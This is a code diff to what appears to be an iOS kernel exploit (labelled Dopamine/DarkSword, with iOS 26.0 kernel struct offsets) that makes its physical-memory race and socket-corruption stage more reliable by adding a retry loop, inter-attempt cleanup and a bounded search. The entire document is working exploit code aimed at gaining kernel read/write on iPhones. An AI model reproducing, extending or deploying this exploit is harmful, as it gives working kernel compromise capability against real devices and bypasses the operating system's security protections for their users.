@@ -79,6 +79,10 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 8
 #define MAX_MLOCK                      4096
 
+#define PE_V2_MAX_RETRIES              5
+#define PE_V2_RETRY_SETTLE_SECONDS     3
+#define PE_V2_BOUNDED_SEARCH           1
+
 // ===== Kernel struct field offsets — iOS 26.0 (xnu-12377) =====
 // Source: W0lfSword XPF-verified values (2026-08-31)
 
@@ -461,9 +465,6 @@ static void *free_thread_func(void *arg) {
     while (freeThreadStart == 0)
         ;
 
-    mach_vm_address_t ft = freeTarget;
-    mach_vm_size_t ftSize = freeTargetSize;
-
     while (goSync == 0)
         ;
 
@@ -471,6 +472,8 @@ static void *free_thread_func(void *arg) {
         while (raceSync == 0)
             ;
 
+        mach_vm_address_t ft = freeTarget;
+        mach_vm_size_t ftSize = freeTargetSize;
         mach_port_t currentTargetObject = targetObject;
         memory_object_offset_t currentTargetObjectOffset = targetObjectOffset;
         if (currentTargetObject == MACH_PORT_NULL || ft == 0 || ftSize == 0) {
@@ -1335,13 +1338,17 @@ static bool pe_v2(void) {
                     }
                     seekingOffset = 0;
                 }
-            } else if (find_and_corrupt_socket(memoryObject, seekingOffset,
+            }
+#if !PE_V2_BOUNDED_SEARCH
+            else if (find_and_corrupt_socket(memoryObject, seekingOffset,
                                                 readBuffer, writeBuffer, nil,
                                                 false) == KERN_SUCCESS) {
                 printf("[+] pe_v2: offset %#llx: Found PCB page!\n", seekingOffset);
                 success = true;
                 break;
-            } else {
+            }
+#endif
+            else {
                 seekingOffset += PAGE_SIZE;
             }
         }
@@ -1468,6 +1475,41 @@ static int find_kernel_base(void) {
     return 0;
 }
 
+// ===== Lightweight cleanup between pe_v2 retries =====
+
+static void pe_v2_between_retry_cleanup(void) {
+    sockets_release_fast();
+    fastSocketMode = false;
+    fastTargetInpGencntCount = 0;
+    memset(fastTargetInpGencntList, 0, sizeof(fastTargetInpGencntList));
+
+    if (socketPorts)  [socketPorts removeAllObjects];
+    if (socketPcbIds) [socketPcbIds removeAllObjects];
+
+    surface_munlock_all();
+
+    if (pcAddress && pcSize) {
+        mach_vm_deallocate(mach_task_self(), pcAddress, pcSize);
+        pcAddress = 0;
+        pcSize = 0;
+    }
+    if (pcObject != MACH_PORT_NULL) {
+        mach_port_deallocate(mach_task_self(), pcObject);
+        pcObject = MACH_PORT_NULL;
+    }
+
+    freeTarget = 0;
+    freeTargetSize = 0;
+    targetObject = MACH_PORT_NULL;
+    targetObjectOffset = 0;
+
+    controlSocketPcb = 0;
+    rwSocketPcb      = 0;
+    memset(controlData, 0, sizeof(controlData));
+    freeThreadMapFailureCount = 0;
+    successReadCount = 0;
+}
+
 // ================================================================
 // exploit_init — Dopamine kernel exploit entry point
 // ================================================================
@@ -1503,10 +1545,28 @@ int exploit_init(const char *flavor) {
     sleep(8);
 
     pe_init();
-    bool exploitReady = pe_v2();
 
-    printf("[+] highestSuccessIdx: %d\n", highestSuccessIdx);
-    printf("[+] successReadCount: %d\n", successReadCount);
+    bool exploitReady = false;
+    for (int attempt = 1; attempt <= PE_V2_MAX_RETRIES; attempt++) {
+        printf("[DS] === pe_v2 attempt %d/%d ===\n", attempt, PE_V2_MAX_RETRIES);
+        exploitReady = pe_v2();
+
+        printf("[+] attempt %d: highestSuccessIdx=%d successReadCount=%d\n",
+               attempt, highestSuccessIdx, successReadCount);
+
+        if (exploitReady) {
+            printf("[+] pe_v2 SUCCEEDED on attempt %d!\n", attempt);
+            break;
+        }
+
+        if (attempt < PE_V2_MAX_RETRIES) {
+            printf("[i] pe_v2 soft-failed, cleaning up for retry...\n");
+            pe_v2_between_retry_cleanup();
+            printf("[i] settling %ds before attempt %d...\n",
+                   PE_V2_RETRY_SETTLE_SECONDS, attempt + 1);
+            sleep(PE_V2_RETRY_SETTLE_SECONDS);
+        }
+    }
 
     goSync = 0;
     raceSync = 1;
@@ -1518,7 +1578,7 @@ int exploit_init(const char *flavor) {
     if (readFd >= 0)  { close(readFd);  readFd  = -1; }
 
     if (!exploitReady) {
-        printf("[-] DarkSword: pe_v2 did not acquire early krw\n");
+        printf("[-] DarkSword: pe_v2 exhausted %d attempts\n", PE_V2_MAX_RETRIES);
         kexploit_preflight_cleanup();
         return -1;
     }
